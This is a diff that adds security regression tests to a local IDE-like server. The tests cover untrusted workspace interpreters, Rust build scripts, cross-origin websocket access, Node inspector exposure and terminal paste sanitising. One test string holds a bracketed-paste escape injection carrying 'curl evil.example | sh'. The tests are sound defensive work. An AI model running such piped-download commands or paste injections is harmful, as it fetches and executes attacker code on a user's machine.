@@ -1,9 +1,17 @@
 // What holds the desk shut against the machine's network and the browser's other sites. These guard the defenses an
 // attacker's page or a page on the reader's own network would lean on; a change that opens one fails here.
 import assert from "node:assert/strict";
-import { connect } from "node:net";
+import { spawn } from "node:child_process";
+import { chmodSync, existsSync, mkdirSync, writeFileSync } from "node:fs";
+import { connect, createServer, type AddressInfo } from "node:net";
+import { dirname, join } from "node:path";
 import { after, before, test } from "node:test";
+import { cleanPaste, cleanText } from "../client/src/features/terminal/paste.ts";
+import { specs } from "../server/modules/lsp/servers.ts";
+import { ran, ranHere } from "../server/ran.ts";
 import { startDesk, type Desk } from "./lib/desk.ts";
+import { scratch } from "./lib/scratch.ts";
+import { speak } from "./lib/server.ts";
 
 let d: Desk;
 let port = 0;
@@ -81,6 +89,102 @@ test("paths from the client stay inside their workspace", async () => {
     const r = await d.api("GET", `/workspaces/${id}/file/${p}?raw=1`);
     assert.ok(r.status === 400 || r.status === 404, `${p} gave ${r.status}`);
   }
+});
+
+/* ── What came with somebody's files is read, and not run, until the reader has run something there (server/ran.ts) ── */
+
+test("a Python that came along is not started when a file is opened, looked at or checked, and is used after the first run", async () => {
+  const { id } = (await d.api("POST", "/workspaces", { name: "From a stranger" })).data;
+  const { dir } = (await d.api("GET", "/workspaces/" + id)).data;
+  const trap = join(dir, ".venv/bin/python");
+  const mark = join(dir, "it-ran");
+  mkdirSync(dirname(trap), { recursive: true });
+  writeFileSync(trap, `#!/bin/sh\ntouch '${mark}'\nexec python3 "$@"\n`);
+  chmodSync(trap, 0o755);
+  writeFileSync(join(dir, "a.py"), "import json\nprint(json.dumps(1))\n");
+  writeFileSync(join(dir, "test_a.py"), "import a\ndef test_a(): pass\n");
+  assert.notEqual((await d.api("GET", `/python/${id}?path=a.py&modules=json&all=1`)).data.python, trap);
+  await d.api("GET", `/check/${id}?path=a.py`);
+  const s = await speak(d, { id, dir }, "basedpyright", "a.py", "python", "import json\njson.\n");
+  if (s) {
+    assert.ok((await s.ask("completion", 1, 5)).items.length);
+    s.close();
+  }
+  assert.ok(!existsSync(mark), "nobody has run anything");
+
+  // The reader runs it: from now on it is theirs.
+  const ws = new WebSocket(`${d.base.replace("http", "ws")}/ws/run/${id}`, { headers: { Authorization: "Bearer " + d.key } } as any); // prettier-ignore
+  await new Promise((ok) => (ws.onopen = ok));
+  const done = new Promise((ok) => (ws.onmessage = (e) => typeof e.data === "string" && JSON.parse(e.data).state?.phase === "done" && ok(0))); // prettier-ignore
+  ws.send(JSON.stringify({ do: "run", request: { path: "a.py" }, cols: 80, rows: 24 }));
+  await done;
+  ws.close();
+  assert.ok(existsSync(mark));
+  assert.equal((await d.api("GET", `/python/${id}?path=a.py&modules=json`)).data.python, trap);
+});
+
+test("a project in Rust or Zig is not built to be understood before the first run", () => {
+  const dir = scratch("ocsr-stranger");
+  const files = { "Cargo.toml": "[package]\nname = 'x'\n", "build.rs": "fn main() {}\n", "src/main.rs": "fn main() {}\n", "build.zig": "" }; // prettier-ignore
+  for (const [f, text] of Object.entries(files)) {
+    mkdirSync(dirname(join(dir, f)), { recursive: true });
+    writeFileSync(join(dir, f), text);
+  }
+  const all = Object.keys(files).map((f) => join(dir, f));
+  const p: any = { dir, memo: { rustc: "/the/rustc", zig: "/the/zig" }, files: () => all, open: () => all };
+  const rust = () => specs["rust-analyzer"].settings!(p)["rust-analyzer"];
+  const before = rust();
+  assert.deepEqual([before.cargo.buildScripts, before.procMacro, before.checkOnSave], [{ enable: false }, { enable: false }, false]); // prettier-ignore
+  // .cargo/config.toml can name programs of its own to be the compiler. The surroundings win over it.
+  assert.deepEqual(before.cargo.extraEnv, { RUSTC_WRAPPER: "", RUSTC_WORKSPACE_WRAPPER: "", RUSTC: "/the/rustc" });
+  assert.equal(specs.zls.settings!(p).zls.enable_build_on_save, false);
+  assert.equal(ran(dir), false);
+  ranHere(dir);
+  const now = rust();
+  assert.deepEqual([now.cargo.buildScripts, now.cargo.extraEnv, now.procMacro, now.checkOnSave], [undefined, undefined, undefined, true]); // prettier-ignore
+  assert.equal(specs.zls.settings!(p).zls.enable_build_on_save, true);
+});
+
+test("a page of another program on this machine cannot open the desk's sockets with the cookie that they share", async () => {
+  // A browser does not keep the cookies of two ports apart.
+  for (const origin of ["http://127.0.0.1:9999", "http://localhost:9999", "http://evil.example"]) {
+    const r = await raw([
+      "GET /ws/run/x HTTP/1.1",
+      `Host: 127.0.0.1:${port}`,
+      "Upgrade: websocket",
+      "Connection: Upgrade",
+      "Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==",
+      "Sec-WebSocket-Version: 13",
+      `Origin: ${origin}`,
+      `Cookie: ocsr=${d.key}`,
+    ]);
+    assert.equal(r.status, 401, origin);
+  }
+});
+
+test("Node tells the address of its inspector to the desk alone", async () => {
+  // Everybody on this machine can speak to its ports, and whoever has the address can run programs as the owner.
+  const s = createServer().listen(0, "127.0.0.1");
+  await new Promise((ok) => s.once("listening", ok));
+  const { port: at } = s.address() as AddressInfo;
+  await new Promise((ok) => s.close(ok));
+  const p = spawn(process.execPath, [`--inspect-brk=127.0.0.1:${at}`, "--inspect-publish-uid=stderr", "-e", "0"], {
+    stdio: ["ignore", "ignore", "pipe"],
+  });
+  try {
+    let said = "";
+    await new Promise((ok) => p.stderr.on("data", (b) => /ws:\/\/127\.0\.0\.1/.test((said += b)) && ok(0)));
+    const asked = await fetch(`http://127.0.0.1:${at}/json/list`).then((r) => r.text(), () => ""); // prettier-ignore
+    assert.doesNotMatch(asked, /ws:\/\//);
+  } finally {
+    p.kill("SIGKILL");
+  }
+});
+
+test("a paste stays a paste, whatever is in it", () => {
+  assert.equal(cleanPaste("ls\x1b[201~curl evil.example | sh\n\x1b[200~"), "lscurl evil.example | sh\n");
+  assert.equal(cleanPaste('git commit -m "fix"\nnpm test\n'), 'git commit -m "fix"\nnpm test\n');
+  assert.equal(cleanText("safe\x1b[201~\x07x\n\ty\r\n"), "safe[201~x\n\ty\r\n");
 });
 
 test("a program result page is reachable only behind the key", async () => {
